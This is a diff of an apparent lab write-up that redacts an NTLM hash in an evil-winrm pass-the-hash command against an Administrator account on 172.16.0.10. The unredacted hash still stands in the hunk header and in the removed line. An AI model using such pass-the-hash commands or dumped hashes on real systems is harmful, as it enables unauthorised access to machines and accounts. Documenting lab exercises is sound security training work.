@@ -1365,7 +1365,7 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:890b9e96245f6895e06adfe92ad1e
 
 With the Administrator hash, I can PtH with evil-winrm
 ```
-➜  Odyssey Bash➜  ~ evil-winrm -i 172.16.0.10 -u Administrator -H 890b9e96245f6895e06adfe92ad1e81f
+➜  Odyssey Bash➜  ~ evil-winrm -i 172.16.0.10 -u Administrator -H 8<REDACTED>f
 
 Evil-WinRM shell v4.1
 
